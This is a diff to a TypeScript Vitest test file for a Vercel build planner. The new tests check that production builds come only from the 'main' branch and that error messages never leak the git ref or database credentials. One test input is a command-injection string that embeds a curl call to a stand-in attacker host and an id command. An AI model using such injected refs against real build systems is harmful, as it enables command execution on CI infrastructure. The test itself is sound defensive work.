@@ -1,11 +1,18 @@
 import { describe, expect, it, vi } from "vitest";
-import { describePlan, planBuild, runPlan, type BuildStep } from "./vercel-build-plan.mts";
+import {
+  PRODUCTION_BRANCH,
+  describePlan,
+  planBuild,
+  runPlan,
+  type BuildStep,
+} from "./vercel-build-plan.mts";
 
 const SECRET_DB = "postgresql://user:s3cretPassDb@ep-db.neon.tech/main?sslmode=require";
 const SECRET_DIRECT = "postgresql://user:s3cretPassDirect@ep-direct.neon.tech/main?sslmode=require";
 
 const PRODUCTION_ENV = {
   VERCEL_ENV: "production",
+  VERCEL_GIT_COMMIT_REF: "main",
   DATABASE_URL: SECRET_DB,
   DIRECT_URL: SECRET_DIRECT,
 };
@@ -42,9 +49,49 @@ describe("vercel-build-plan", () => {
       expect(planBuild({ VERCEL_ENV: undefined, DATABASE_URL: SECRET_DB })).toEqual(["next-build"]);
     });
 
+    it("exports main as the production branch", () => {
+      expect(PRODUCTION_BRANCH).toBe("main");
+    });
+
+    it("throws when production has no VERCEL_GIT_COMMIT_REF (vercel --prod from CLI)", () => {
+      const env = { ...PRODUCTION_ENV, VERCEL_GIT_COMMIT_REF: undefined };
+      const message = thrownMessage(() => planBuild(env));
+      expect(message).toContain("VERCEL_GIT_COMMIT_REF");
+      expect(message).toContain("main");
+      expect(message).not.toContain("s3cretPass");
+    });
+
+    it.each([
+      ["a PR branch", "feature/T050-drop-note"],
+      ["an attacker-chosen ref", "x$(curl evil.example)`id`"],
+      ["uppercase MAIN", "MAIN"],
+      ["padded main", " main "],
+      ["empty", ""],
+    ])("throws for production built from %s, without echoing the ref", (_label, ref) => {
+      const message = thrownMessage(() => planBuild({ ...PRODUCTION_ENV, VERCEL_GIT_COMMIT_REF: ref }));
+      expect(message).toContain("VERCEL_GIT_COMMIT_REF");
+      expect(message).toContain("main");
+      if (ref.trim() !== "" && ref.trim().toLowerCase() !== "main") expect(message).not.toContain(ref);
+      expect(message).not.toContain("evil.example");
+      expect(message).not.toContain("s3cretPass");
+    });
+
+    it("rejects a non-main ref even when DB variables are missing too", () => {
+      const message = thrownMessage(() =>
+        planBuild({ VERCEL_ENV: "production", VERCEL_GIT_COMMIT_REF: "feature/x" }),
+      );
+      expect(message).toContain("VERCEL_GIT_COMMIT_REF");
+      expect(message).not.toContain("feature/x");
+    });
+
+    it("ignores VERCEL_GIT_COMMIT_REF outside production", () => {
+      expect(planBuild({ VERCEL_ENV: "preview", VERCEL_GIT_COMMIT_REF: "feature/x" })).toEqual(["next-build"]);
+      expect(planBuild({ VERCEL_GIT_COMMIT_REF: "main" })).toEqual(["next-build"]);
+    });
+
     it("throws naming DATABASE_URL when it is missing on production, without leaking DIRECT_URL", () => {
       const message = thrownMessage(() =>
-        planBuild({ VERCEL_ENV: "production", DIRECT_URL: SECRET_DIRECT }),
+        planBuild({ VERCEL_ENV: "production", VERCEL_GIT_COMMIT_REF: "main", DIRECT_URL: SECRET_DIRECT }),
       );
       expect(message).toContain("DATABASE_URL");
       expect(message).not.toContain("DIRECT_URL");
@@ -54,7 +101,7 @@ describe("vercel-build-plan", () => {
 
     it("throws naming DIRECT_URL when it is missing on production, without leaking DATABASE_URL", () => {
       const message = thrownMessage(() =>
-        planBuild({ VERCEL_ENV: "production", DATABASE_URL: SECRET_DB }),
+        planBuild({ VERCEL_ENV: "production", VERCEL_GIT_COMMIT_REF: "main", DATABASE_URL: SECRET_DB }),
       );
       expect(message).toContain("DIRECT_URL");
       expect(message).not.toContain("DATABASE_URL");
@@ -63,7 +110,7 @@ describe("vercel-build-plan", () => {
     });
 
     it("throws naming both variables when both are missing", () => {
-      const message = thrownMessage(() => planBuild({ VERCEL_ENV: "production" }));
+      const message = thrownMessage(() => planBuild({ VERCEL_ENV: "production", VERCEL_GIT_COMMIT_REF: "main" }));
       expect(message).toContain("DATABASE_URL");
       expect(message).toContain("DIRECT_URL");
     });
@@ -73,7 +120,7 @@ describe("vercel-build-plan", () => {
       ["whitespace", "   \t"],
     ])("treats a %s DATABASE_URL as missing", (_label, blank) => {
       const message = thrownMessage(() =>
-        planBuild({ VERCEL_ENV: "production", DATABASE_URL: blank, DIRECT_URL: SECRET_DIRECT }),
+        planBuild({ VERCEL_ENV: "production", VERCEL_GIT_COMMIT_REF: "main", DATABASE_URL: blank, DIRECT_URL: SECRET_DIRECT }),
       );
       expect(message).toContain("DATABASE_URL");
       expect(message).not.toContain("s3cretPass");
@@ -81,7 +128,7 @@ describe("vercel-build-plan", () => {
 
     it("treats a blank DIRECT_URL as missing", () => {
       const message = thrownMessage(() =>
-        planBuild({ VERCEL_ENV: "production", DATABASE_URL: SECRET_DB, DIRECT_URL: " " }),
+        planBuild({ VERCEL_ENV: "production", VERCEL_GIT_COMMIT_REF: "main", DATABASE_URL: SECRET_DB, DIRECT_URL: " " }),
       );
       expect(message).toContain("DIRECT_URL");
       expect(message).not.toContain("s3cretPass");
@@ -95,6 +142,7 @@ describe("vercel-build-plan", () => {
       expect(text).toContain("VERCEL_ENV=production");
       expect(text).toContain("prisma migrate deploy");
       expect(text).toContain("next build");
+      expect(text).toContain("nhánh main");
       expect(text).not.toContain("s3cretPass");
       expect(text).not.toContain("neon.tech");
       expect(text).not.toContain("postgresql://");
@@ -107,6 +155,11 @@ describe("vercel-build-plan", () => {
       expect(text).toContain("không migrate");
       expect(text).not.toContain("migrate deploy");
       expect(text).not.toContain("s3cretPass");
+    });
+
+    it("never echoes the git ref of a non-production build", () => {
+      const env = { VERCEL_ENV: "preview", VERCEL_GIT_COMMIT_REF: "feature/secret-branch" };
+      expect(describePlan(env, planBuild(env))).not.toContain("secret-branch");
     });
 
     it("prints development as-is", () => {
